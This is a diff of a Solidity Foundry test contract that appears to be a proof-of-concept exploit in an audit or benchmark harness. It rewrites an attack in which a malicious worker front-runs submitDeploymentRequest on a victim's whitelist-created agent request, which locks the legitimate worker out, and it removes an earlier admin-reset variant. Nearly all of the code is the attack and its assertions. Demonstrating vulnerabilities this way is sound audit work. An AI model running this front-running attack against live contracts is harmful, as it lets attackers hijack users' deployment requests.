@@ -2,75 +2,63 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
+import "../MockERC721.sol";
 
 contract Exploit_108_L12_r1 is ExhibitHarness {
-    address internal constant USER = address(0xBEEF);
-    address internal constant LEGIT_WORKER = address(0xCAFE);
-    address internal constant ATTACKER = address(0xBAD);
+    MockERC721 internal nft;
 
-    function _configurePayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 10e18);
-
-        mockToken.mint(USER, 1000e18);
-        vm.prank(USER);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _createRequest(bytes32 pid) private returns (bytes32) {
-        vm.prank(USER);
-        return blueprint.createAgentWithToken(
-            pid,
-            "base64Proposal",
-            address(0),
-            "https://server.example",
-            address(mockToken)
-        );
-    }
-
-    function _probeLegitClaim(bytes32 pid, bytes32 req) private returns (bool) {
-        vm.prank(LEGIT_WORKER);
-        return _probe(
-            "legitWorkerClaimsDeployment",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req)
-        );
-    }
+    address internal constant VICTIM1 = address(0xB0B1);
+    address internal constant VICTIM2 = address(0xB0B2);
+    address internal constant ATTACKER_WORKER = address(0xBAD);
+    address internal constant LEGIT_WORKER = address(0x600D);
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _configurePayment();
-
-        // Before attack: a legitimate worker can claim a fresh deployment request.
-        bytes32 pid1 = bytes32(uint256(1));
-        bytes32 req1 = _createRequest(pid1);
-        bool okBefore = _probeLegitClaim(pid1, req1);
-        assertTrue(okBefore, "legit worker should claim fresh request before attack");
-
-        // Attack: malicious worker claims a fresh request first.
-        bytes32 pid2 = bytes32(uint256(2));
-        bytes32 req2 = _createRequest(pid2);
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(pid2, req2);
-
-        // Admin remediation attempt: resetAgentCreationStatus only touches
-        // whitelistUsers and nftTokenIdMap, not requestDeploymentStatus.
-        blueprint.resetAgentCreationStatus(USER, 0);
-
-        (bool ok, bytes memory ret) = address(blueprint).staticcall(
-            abi.encodeWithSignature("requestDeploymentStatus(bytes32)", req2)
-        );
-        assertTrue(ok, "status read failed");
-        (uint8 status, address deployWorker) = abi.decode(ret, (uint8, address));
-        assertEq(status, 2, "request should remain Pickup");
-        assertEq(deployWorker, ATTACKER, "request should remain bound to attacker");
-
-        // After attack and admin reset: legitimate worker cannot claim the fresh request.
-        bool okAfter = _probeLegitClaim(pid2, req2);
-        assertFalse(okAfter, "legit worker must be blocked after attacker claim and admin reset");
-
         _impact("cond_front_run", 1);
-        _impact("cond_admin_action", 1);
+
+        _setupWhitelistFlow();
+
+        bytes32 p1 = keccak256("whitelist-project-1");
+        vm.prank(VICTIM1);
+        bytes32 req1 = blueprint.createAgentWithWhitelistUsers(
+            p1, "proposal-1", address(0), "app.crestal.network", 1
+        );
+
+        bytes memory claim1 = abi.encodeWithSelector(
+            bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)")), p1, req1
+        );
+        vm.startPrank(LEGIT_WORKER);
+        bool okBefore = _probe("legitWorkerClaimsWhitelistRequest", address(blueprint), claim1);
+        vm.stopPrank();
+        assertTrue(okBefore, "legit worker should claim before attack");
+
+        bytes32 p2 = keccak256("whitelist-project-2");
+        vm.prank(VICTIM2);
+        bytes32 req2 = blueprint.createAgentWithWhitelistUsers(
+            p2, "proposal-2", address(0), "app.crestal.network", 2
+        );
+
+        vm.prank(ATTACKER_WORKER);
+        blueprint.submitDeploymentRequest(p2, req2);
+
+        (, address claimedWorker) = blueprint.requestDeploymentStatus(req2);
+        assertEq(claimedWorker, ATTACKER_WORKER, "attacker worker should own request");
+
+        bytes memory claim2 = abi.encodeWithSelector(
+            bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)")), p2, req2
+        );
+        vm.startPrank(LEGIT_WORKER);
+        bool okAfter = _probe("legitWorkerClaimsWhitelistRequest", address(blueprint), claim2);
+        vm.stopPrank();
+        assertFalse(okAfter, "legit worker should be blocked after attack");
+    }
+
+    function _setupWhitelistFlow() private {
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+        blueprint.addWhitelistAddress(VICTIM1);
+        blueprint.addWhitelistAddress(VICTIM2);
+        nft.mint(VICTIM1, 1);
+        nft.mint(VICTIM2, 2);
     }
 }
